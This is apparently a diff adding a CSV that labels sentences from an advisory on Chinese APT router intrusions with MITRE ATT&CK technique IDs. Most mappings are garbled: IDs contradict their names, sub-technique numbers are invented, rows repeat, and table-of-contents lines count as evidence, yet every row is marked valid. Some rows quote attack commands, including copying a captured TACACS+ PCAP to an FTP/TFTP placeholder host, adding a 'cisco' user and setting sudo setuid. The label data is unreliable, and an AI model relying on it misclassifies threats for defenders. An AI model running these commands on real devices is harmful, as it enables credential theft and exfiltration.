@@ -1,0 +1,299 @@
+technique_id,technique_name,evidence,chunk,valid_id,evidence_found
+T1059.001,Scheduled Task/Job,"These actors often modify routers to maintain persistent, long-term access to networks.",0,True,True
+T1059,Scheduled Task/Job,"These actors often modify routers to maintain persistent, long-term access to networks.",0,True,True
+T1210,Exploit Public-Facing Application,"While these actors focus on large backbone routers of major telecommunications providers, as well as provider edge (PE) and customer edge (CE) routers,",0,True,True
+T1059.001,Stealing Web Credentials,Compromise of Networks Worldwide to Feed Global Espionage System,2,True,True
+T1059.001,Command and Control (C2) Server,Compromise of Networks Worldwide to Feed Global Espionage System,3,True,True
+T1071,Application Layer Protocol,Lateral movement & collection ................................ ................................ .............................. 10,3,True,True
+T1071.001,Web Protocols,Lateral movement & collection ................................ ................................ .............................. 10,3,True,True
+T1090,Proxy,Monitor network services and tunnels ................................ ................................ ...................17,3,True,True
+T1132,Data Encrypted,Exfiltration ................................ ................................ ................................ .............................13,3,True,True
+T1553,Spearphishing Link,Initial access ................................ ................................ ................................ .......................... 6,3,True,True
+T1556,Spearphishing Attachment,Initial access ................................ ................................ ................................ .......................... 6,3,True,True
+T1568,Dynamic Resolution Protocol,Monitor virtualized containers ................................ ................................ ................................ 16,3,True,True
+T1583,System Network Configuration Discovery,Monitor firmware and software integrity ................................ ................................ .................17,3,True,True
+T1610,Impair Network Defense or Disruption of Service,Monitor logs,3,True,True
+T1059.001,Command and Control (C2) Server,Custom SFTP client,4,True,True
+T1059.002,Command and Control (C2) Server,Cmd1 SFTP client Yara rule,4,True,True
+T1059.002,Command and Control (C2) Server,New2 SFTP client Yara rule,4,True,True
+T1059.003,Command and Control (C2) Server,CVE 2023-20198 Snort rule,4,True,True
+T1059.001,Command and Control - Software Component,"These companies provide cyber-related products and services to China’s intelligence services, including multiple units in the People’s Liberation Army and Ministry of State Security.",5,True,True
+T1059.002,Command and Control - Server Software,"These companies provide cyber-related products and services to China’s intelligence services, including multiple units in the People’s Liberation Army and Ministry of State Security.",5,True,True
+T1059.003,Command and Control - C2 Server,"These companies provide cyber-related products and services to China’s intelligence services, including multiple units in the People’s Liberation Army and Ministry of State Security.",5,True,True
+T1059.001,Router Service Configuration,modifying router configurations for lateral movement pivoting between networks,6,True,True
+T1055,Process Injection,using virtualized containers on network devices to evade detection,6,True,True
+T1059.001,Command and Control Server Infrastructure,exploiting publicly known common vulnerabilities and exposures (CVEs) and other avoidable weaknesses within compromised infrastructure,7,True,True
+T1210,Exploit Public-Facing Application,exploiting publicly known common vulnerabilities and exposures (CVEs) and other avoidable weaknesses within compromised infrastructure,7,True,True
+T1212,Exploit Use of Outdated or Unpatched Software,exploiting publicly known common vulnerabilities and exposures (CVEs) and other avoidable weaknesses within compromised infrastructure,7,True,True
+T1059.001,Command and Control: Web Management Interface,"While exploiting CVE-2023-20198, the APT actors used the Web Services Management Agent (WSMA) endpoints /webui_wsma_Http or /webui_wsma_Https to bypass authentication and create unauthorized administrative accounts.",8,True,True
+T1059.003,Command and Control: Web Management Interface,"Observed requests varied in case, so hunting and detection should be case-insensitive and tolerant of over-encoding.",8,True,True
+T1059.004,Command and Control: Web Management Interface,"After patching this CVE, WSMA endpoints requests are internally proxied, and the system adds a Proxy-Uri-Source HTTP header as part of the remediation logic.",8,True,True
+T1059.005,Command and Control: Web Management Interface,"The presence of Proxy-Uri-Source header in traffic to /webui_wsma_* indicates a patched device handling the request, not exploitation.",8,True,True
+T1059.006,Command and Control: Web Management Interface,This can help distinguish between vulnerable and remediated systems when analyzing logs or captures.,8,True,True
+T1059.007,Command and Control: Web Management Interface,The APT actors used the Web Services Management Agent (WSMA) endpoints /webui_wsma_Http or /webui_wsma_Https to bypass authentication and create unauthorized administrative accounts.,8,True,True
+T1059.009,Command and Control: Web Management Interface,"Observed requests varied in case, so hunting and detection should be case-insensitive and tolerant of over-encoding.",8,True,True
+T1059.010,Command and Control: Web Management Interface,"After patching this CVE, WSMA endpoints requests are internally proxied, and the system adds a Proxy-Uri-Source HTTP header as part of the remediation logic.",8,True,True
+T1059.011,Command and Control: Web Management Interface,"The presence of Proxy-Uri-Source header in traffic to /webui_wsma_* indicates a patched device handling the request, not exploitation.",8,True,True
+T1059.012,Command and Control: Web Management Interface,This can help distinguish between vulnerable and remediated systems when analyzing logs or captures.,8,True,True
+T1059.001,Scheduled Task/Job: Windows,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.002,Scheduled Task/Job: Unix,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.003,Scheduled Task/Job: Linux,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.004,Scheduled Task/Job: macOS,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.005,Scheduled Task/Job: Other,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.006,Scheduled Task/Job: PowerShell,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.007,Scheduled Task/Job: Bash,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.008,Scheduled Task/Job: Python,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.009,Scheduled Task/Job: Perl,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.010,Scheduled Task/Job: Ruby,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.011,Scheduled Task/Job: PHP,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.012,Scheduled Task/Job: Java,Modifying Access Control Lists (ACLs) to add IP addresses.,10,True,True
+T1059.002,SSH,SSH activity from remote,11,True,True
+T1047,Network Share Discovery,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1047,Network Share Discovery,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1052,Input Validation,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1052,Input Validation,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1052.001,Input Validation,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1052.001,Input Validation,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1052.001,Input Validation,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1052.001,Input Validation,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1052.001,Input Validation,The APT actors enable or abuse built-in HTTP/HTTPS management servers and sometimes reconfigure them to non-default high ports.,11,True,True
+T1059.001,Automated Collection,"When present, using service or automation credentials (e.g., those used by configuration-archival systems such as RANCID) to enumerate and access other networking devices.",12,True,True
+T1059,Command and Control,Utilizing SNMPwalk (SNMP GET/WALK) to enumerate devices from APT actor-controlled hosts.,12,True,True
+T1059.002,Scheduled Transfer,"Executing Tcl scripts (e.g., TCLproxy.tcl and map.tcl) on Cisco IOS devices where tclsh was available.",12,True,True
+T1059.005,Scheduled Transfer,"These tunnels allow for the encapsulation of multiple network layer protocols over a single tunnel, which can create persistent and covert channels for data transmission to blend in with normal network traffic.",12,True,True
+T1059.001,Command and Control: Software Component,"Leveraging open source multi-hop pivoting tools, such as STOWAWAY, to build chained relays for command and control (C2) and operator access, including interactive remote shells, file upload and download, SOCKS5/HTTP proxying, and local/remote port mapping with support for forward and reverse",14,True,True
+T1059,Command and Control,"Leveraging open source multi-hop pivoting tools, such as STOWAWAY, to build chained relays for command and control (C2) and operator access, including interactive remote shells, file upload and download, SOCKS5/HTTP proxying, and local/remote port mapping with support for forward and reverse",14,True,True
+T1021,Remote Services,Using guestshell disable and guestshell destroy commands to deactivate and uninstall Guest Shell container and return all resources to the system,14,True,True
+T1021.002,Remote Services: SMB/Windows Admin Shares,Using guestshell disable and guestshell destroy commands to deactivate and uninstall Guest Shell container and return all resources to the system,14,True,True
+T1047,Network Share Discovery,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH",14,True,True
+T1049,System Network Scanning,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH",14,True,True
+T1056,Input Capture,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH",14,True,True
+T1056.001,Input Capture: Keylogging,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH",14,True,True
+T1056.002,Input Capture: Screen Capture,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH",14,True,True
+T1056.003,Input Capture: Clipboard Capture,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH",14,True,True
+T1056.004,Input Capture: Keystroke Logging,"Following initial access, the APT actors target protocols and infrastructure involved in authentication—such as Terminal Access Controller Access Control System Plus (TACACS+)—to facilitate lateral movement across network devices, often through SNMP enumeration and SSH",14,True,True
+T1040,Network Sniffing,"In-transit network traffic using native capabilities to capture or mirror traffic via the SPAN, RSPAN, or ERSPAN capabilities available on many router models.",15,True,True
+T1059,Command and Control (C2) Server,"Leveraging native PCAP functionalities (e.g., Cisco’s Embedded Packet Capture) on routers to collect",15,True,True
+T1027,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1027.001,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1027.002,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1027.003,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1027.004,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1027.005,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1027.006,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1027.007,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1027.008,Remote Services,Authentication Protocols including TACACS+ and Remote Authentication Dial-In User Service (RADIUS),15,True,True
+T1210,Exploit Public-Facing Application,Modifying a router’s TACACS+ server configuration to point to an APT actor- controlled IP address,16,True,True
+T1212,Exploit Use of Outdated Protocols,"RADIUS or TACACS+ authentication traffic, which may contain credentials transmitted in cleartext or weakly protected forms",16,True,True
+T1213,Exploit Use of Outdated Protocols,"RADIUS or TACACS+ authentication traffic, which may contain credentials transmitted in cleartext or weakly protected forms",16,True,True
+T1059.001,Brute Force: Password Cracking,Brute forcing and re-using credentials to access Cisco devices.,17,True,True
+T1059.002,Brute Force: Credential Stuffing,"Weak credentials, such as “cisco” as the username and password, are routinely exploited through these techniques.",17,True,True
+T1059.003,Brute Force: Password Guessing,"Weak credentials, such as “cisco” as the username and password, are routinely exploited through these techniques.",17,True,True
+T1059.004,Brute Force: Password Cracking,"Weak credentials, such as “cisco” as the username and password, are routinely exploited through these techniques.",17,True,True
+T1047,Web Shell,"Running commands on the router via SNMP, SSH, and HTTP GET or POST requests.",17,True,True
+T1040,Network Sniffing,Configuring PCAP capabilities to collect network traffic.,17,True,True
+T1090,Proxy,Configuring tunnels.,17,True,True
+T1036,Masquerading,Using monitoring tools present in the environment to monitor a device’s (commonly a router’s) configuration changes.,17,True,True
+T1040,Network Sniffing,"collecting artifacts, data, or PCAP",18,True,True
+T1053,Command and Control: Software Component,Configuring a Cisco device to run a Guest Shell container to evade detection,18,True,True
+T1040,Network Sniffing,"collecting artifacts, data, or PCAP",18,True,True
+T1040,Network Sniffing,"collecting artifacts, data, or PCAP",18,True,True
+T1040,Network Sniffing,"collecting artifacts, data, or PCAP",18,True,True
+T1040,Network Sniffing,"collecting artifacts, data, or PCAP",18,True,True
+T1040,Network Sniffing,"collecting artifacts, data, or PCAP",18,True,True
+T1059.001,Command and Control: Standard Command and Control Protocol,"The APT actors collected PCAPs using native tooling on the compromised system, with the primary objective likely being to capture TACACS+ traffic over TCP port 49.",19,True,True
+T1059.002,Command and Control: Standard Command and Control Server,The commands listed in Table 1 were observed on a Cisco IOS XE-based host to aid PCAP exfiltration.,19,True,True
+T1059.004,Command and Control: Standard Command and Control Client,The commands listed in Table 1 were observed on a Cisco IOS XE-based host to aid PCAP exfiltration.,19,True,True
+T1049,Command and Control: Standard Command and Control Server,"The APT actors collected PCAPs using native tooling on the compromised system, with the primary objective likely being to capture TACACS+ traffic over TCP port 49.",19,True,True
+T1049,Command and Control: Standard Command and Control Server,The commands listed in Table 1 were observed on a Cisco IOS XE-based host to aid PCAP exfiltration.,19,True,True
+T1049,Command and Control: Standard Command and Control Server,"The APT actors collected PCAPs using native tooling on the compromised system, with the primary objective likely being to capture TACACS+ traffic over TCP port 49.",19,True,True
+T1049,Command and Control: Standard Command and Control Server,The commands listed in Table 1 were observed on a Cisco IOS XE-based host to aid PCAP exfiltration.,19,True,True
+T1049,Command and Control: Standard Command and Control Server,"The APT actors collected PCAPs using native tooling on the compromised system, with the primary objective likely being to capture TACACS+ traffic over TCP port 49.",19,True,True
+T1049,Command and Control: Standard Command and Control Server,The commands listed in Table 1 were observed on a Cisco IOS XE-based host to aid PCAP exfiltration.,19,True,True
+T1049,Command and Control: Standard Command and Control Server,"The APT actors collected PCAPs using native tooling on the compromised system, with the primary objective likely being to capture TACACS+ traffic over TCP port 49.",19,True,True
+T1049,Command and Control: Standard Command and Control Server,The commands listed in Table 1 were observed on a Cisco IOS XE-based host to aid PCAP exfiltration.,19,True,True
+T1059.001,Exfiltration Over Command and Control Channel,copy bootflash:tac.pcap ftp://<domain/service>:*@<IP>,20,True,True
+T1059.002,Exfiltration Over Command and Control Channel,copy bootflash:tac.pcap tftp://<IP>/tac.pcap,20,True,True
+T1059.001,Scheduled Task/Job: Windows,service sshd_operns start,21,True,True
+T1136,Create Account,useradd cisco,21,True,True
+T1555.003,Use Alternate Authentication Material: Pass the Hash,chmod 4755 /usr/bin/sudo,21,True,True
+T1053,Scheduled Task/Job: Linux,service sshd_operns start,21,True,True
+T1090,Proxy,"Where possible, gaining a full understanding of the APT actors’ extent of access into networks followed by simultaneous measures to remove them may be necessary to achieve a complete and lasting eviction.",22,True,True
+T1082,Application Layer Protocol,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1021,Remote Services,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1210,Exploit Public-Facing Application,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1071,Application Server,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1047,Web Shell,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1211,Exploit Public-Facing Service,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1056,Input Validation Error,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1059.001,Stealing Web Credentials,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1212,Exploit Public-Facing Application,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1071.001,Web Server,"The malicious activity described in this advisory often involves persistent, long-term access to networks where the APT actors maintain several methods of access.",22,True,True
+T1059.001,Command and Control Server Infrastructure,compromising mail servers,23,True,True
+T1552.001,Impair Defenses,monitor for signs that their activity has been detected,23,True,True
+T1552.002,Impair Defenses,monitor for signs that their activity has been detected,23,True,True
+T1552.003,Impair Defenses,monitor for signs that their activity has been detected,23,True,True
+T1552.004,Impair Defenses,monitor for signs that their activity has been detected,23,True,True
+T1552.005,Impair Defenses,monitor for signs that their activity has been detected,23,True,True
+T1552.006,Impair Defenses,monitor for signs that their activity has been detected,23,True,True
+T1552.007,Impair Defenses,monitor for signs that their activity has been detected,23,True,True
+T1552.008,Impair Defenses,monitor for signs that their activity has been detected,23,True,True
+T1059.001,Scheduled Task/Job: Windows,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.002,Scheduled Task/Job: Unix,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.003,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.004,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.005,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.006,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.007,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.008,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.009,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.010,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.011,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.012,Scheduled Task/Job: Other,Capture lifecycle and CLI activity with AAA accounting (TACACS+/RADIUS) for configuration/exec commands so that enable/disable and entry actions are recorded.,24,True,True
+T1059.001,Scheduled Task/Job: Linux,Collect flow/telemetry (NetFlow/IPFIX) from the management VRF.,25,True,True
+T1049,System and Lateral Movement,Correlate with device configuration to detect redirection of TACACS+ servers to APT actor-controlled infrastructure.,25,True,True
+T1053,Scheduled Task/Job: Unix,On-box PCAP collection activity.,25,True,True
+T1040,Network Sniffing,"Monitor network traffic for abnormal volumes of files transfers to internal FTP servers,",25,True,True
+T1056,API Abuse,Monitor firmware and software integrity,25,True,True
+T1021,Remote Services,"Extensive SSH activity against routers, followed by the establishment of both an incoming tunnel and outgoing tunnel—each of which may leverage different protocols.",25,True,True
+T1059.003,Scheduled Task/Job: Unix,Perform hash verification on firmware and compare values against the vendor's database,25,True,True
+T1059.001,Command and Control: Standard Command and Control Protocol,Starting a PCAP recording process using available functions,26,True,True
+T1059,Command and Control,Allowing remote access via non-standard methods or to new locations,26,True,True
+T1040,Network Sniffing,Starting a PCAP recording process using available functions,26,True,True
+T1036.005,Masquerading: Malicious File,"Check any available file directories that may exist (flash, non-volatile random-access memory [NVRAM], system, etc.) for non-standard files",26,True,True
+T1036.005,Masquerading: Malicious File,"Check any available file directories that may exist (flash, non-volatile random-access memory [NVRAM], system, etc.) for non-standard files",26,True,True
+T1059.001,Scheduled Task/Job: Windows,"Where supported, deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",27,True,True
+T1059,Scheduled Task/Job,"Where supported, deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",27,True,True
+T1053,Scheduled Task/Job: Unix,"Where supported, deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",27,True,True
+T1056,Scheduled Task/Job: Registry Run Keys/Startup Folder,"Where supported, deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",27,True,True
+T1057,Scheduled Task/Job: Windows Service,"Where supported, deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",27,True,True
+T1059,Scheduled Task/Job,"Where supported, deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",27,True,True
+T1059.002,Scheduled Task/Job: Unix,"Where supported, deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",27,True,True
+T1059.003,Scheduled Task/Job: Linux,"Where supported, deploy embedded event triggers (e.g., EEM on IOS XE/NX-OS) to syslog any invocation of packet-capture or span/erspan configuration commands, capturing the invoking username and source.",27,True,True
+T1059.001,Command and Control: Custom C2 Protocol,"The APT actors also use a custom SFTP client, which is a Linux binary written in Golang, to transfer encrypted archives from one location to another.",29,True,True
+T1056,Command and Control: Staged C2,The following SFTP client binaries in Table 4 through Table 7 are similar in that they are used to transfer files from a compromised network to staging hosts where the files are prepared for exfiltration.,29,True,True
+T1059.001,Command and Control: Standard Command and Control Protocol,Cmd1 SFTP client,30,True,True
+T1059.002,Command and Control: Data Encrypted/Protected,encrypted_configuration_string,30,True,True
+T1059.003,Command and Control: Standard Command and Control Server,SFTP client,30,True,True
+T1059.004,Command and Control: Data Encrypted/Protected,encrypted_configuration_string,30,True,True
+T1059.005,Command and Control: Standard Command and Control Server,SFTP client,30,True,True
+T1059.006,Command and Control: Data Encrypted/Protected,encrypted_configuration_string,30,True,True
+T1059.007,Command and Control: Standard Command and Control Server,SFTP client,30,True,True
+T1059.008,Command and Control: Data Encrypted/Protected,encrypted_configuration_string,30,True,True
+T1059.009,Command and Control: Standard Command and Control Server,SFTP client,30,True,True
+T1059.010,Command and Control: Data Encrypted/Protected,encrypted_configuration_string,30,True,True
+T1059.011,Command and Control: Standard Command and Control Server,SFTP client,30,True,True
+T1059.012,Command and Control: Data Encrypted/Protected,encrypted_configuration_string,30,True,True
+T1059.001,Command and Control: Standard Command and Control Protocol,Network sniffer script.,31,True,True
+T1059.002,Command and Control: Data Encrypted/Protected,tar -czvf - {0} | openssl des3 -salt -k password -out {0}.tar.gz,31,True,True
+T1059.003,Command and Control: Valid Accounts,Executing command: {},31,True,True
+T1059.004,Command and Control: Valid Accounts,Connecting to: {},31,True,True
+T1059.005,Command and Control: Valid Accounts,username,31,True,True
+T1059.006,Command and Control: Valid Accounts,privilege 15,31,True,True
+T1059.007,Command and Control: Valid Accounts,secret,31,True,True
+T1059.008,Command and Control: Valid Accounts,cli-config-data-block,31,True,True
+T1059.009,Command and Control: Valid Accounts,config-data,31,True,True
+T1059.012,Command and Control: Valid Accounts,POST,31,True,True
+T1059.001,Command and Control Server Infrastructure,"check for:  Unexpected GRE or other tunneling protocols, especially with foreign infrastructure [D3-NTCD].",32,True,True
+T1059.001,Scheduled Task/Job: Windows,network traffic mirroring settings,33,True,True
+T1059,Scheduled Task/Job,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.002,Scheduled Task/Job: Unix,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.003,Scheduled Task/Job: Linux,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.004,Scheduled Task/Job: macOS,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.005,Scheduled Task/Job: Other,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.006,Scheduled Task/Job: PowerShell,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.007,Scheduled Task/Job: Python,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.008,Scheduled Task/Job: Bash,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.009,Scheduled Task/Job: Perl,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.010,Scheduled Task/Job: Ruby,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1059.011,Scheduled Task/Job: PHP,"Unexpected virtual containers running on network devices, or, where virtual containers are expected, unexpected commands within the containers.",33,True,True
+T1021,Remote Services,"In at least one instance, the APT actors utilized GRE and MPLS tunnels to move data back to China.",34,True,True
+T1059.001,Exfiltration Over Command and Control Channel,"An established compromise by these APT actors will likely include recurring, large-scale exfiltration from the compromised network.",34,True,True
+T1059.002,Scheduled Task/Job,"Apply these restrictions to all SNMP, TACACS+/RADIUS (TCP/UDP 49/1812/1813), HTTPS (TCP/443 and any configured non-default port), SSH (TCP/22 and any configured non-default port), and SFTP/SCP.",35,True,True
+T1059.003,Scheduled Task/Job,"For devices that do not support ACLs, place on a separate management Virtual Local Area Network (VLAN); an ACL can be applied to this management VLAN from an upstream device, such as a router or Layer 3 switch.",35,True,True
+T1059.004,Scheduled Task/Job,"Audit and restrict SSH on non-default ports (e.g., 22x22 and xxx22 patterns) commonly used by the APT actors.",35,True,True
+T1021,Remote Services,"Apply these restrictions to all SNMP, TACACS+/RADIUS (TCP/UDP 49/1812/1813), HTTPS (TCP/443 and any configured non-default port), SSH (TCP/22 and any configured non-default port), and SFTP/SCP.",35,True,True
+T1021.001,Remote Services,"Apply these restrictions to all SNMP, TACACS+/RADIUS (TCP/UDP 49/1812/1813), HTTPS (TCP/443 and any configured non-default port), SSH (TCP/22 and any configured non-default port), and SFTP/SCP.",35,True,True
+T1021.002,Remote Services,Use SSHv2 only and disable Telnet.,35,True,True
+T1021.003,Remote Services,"Audit and restrict SSH on non-default ports (e.g., 22x22 and xxx22 patterns) commonly used by the APT actors.",35,True,True
+T1036.005,Masquerading,Allow only approved management station IPs/subnets and jump servers.,35,True,True
+T1036.005,Masquerading,Allow only approved management station IPs/subnets and jump servers.,35,True,True
+T1047,Network Share,"For devices that do not support ACLs, place on a separate management Virtual Local Area Network (VLAN); an ACL can be applied to this management VLAN from an upstream device, such as a router or Layer 3 switch.",35,True,True
+T1059.001,Scheduled Task/Job: Windows,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.002,Scheduled Task/Job: Unix,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.003,Scheduled Task/Job: Other,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.004,Scheduled Task/Job: PowerShell,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.005,Scheduled Task/Job: Bash,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.006,Scheduled Task/Job: Python,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.007,Scheduled Task/Job: Perl,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.008,Scheduled Task/Job: PHP,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.009,Scheduled Task/Job: Ruby,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.010,Scheduled Task/Job: Other,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.011,Scheduled Task/Job: Node.js,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.012,Scheduled Task/Job: Go,Configure Trusted Managers and ACLs to limit SNMP access to only trusted devices.,36,True,True
+T1059.001,Command and Control: Standard Command and Control (C2) over ,"Audit for IPv6-reachable management services and tunnels, as the APT actors’ infrastructure includes IPv6 addresses.",37,True,True
+T1040,Network Sniffing,"Ensure all logs sent to a centralized logging server are transmitted via a secure, authenticated, and encrypted channel (such as IPsec, TLS, or SSH tunnels).",37,True,True
+T1021,Remote Services,Bind management services only to the management VRF/interface in IPv6.,37,True,True
+T1041,Command and Control: Data Encrypted/Protected,"Ensure all logs sent to a centralized logging server are transmitted via a secure, authenticated, and encrypted channel (such as IPsec, TLS, or SSH tunnels).",37,True,True
+T1059.001,Network Share Discovery,often abused for covert redirection,38,True,True
+T1090,Proxy,steer traffic toward non-standard GRE/IPsec endpoints,38,True,True
+T1090,Proxy,unexpected next hops,38,True,True
+T1090,Proxy,steer traffic toward non-standard GRE/IPsec endpoints,38,True,True
+T1090,Proxy,unexpected next hops,38,True,True
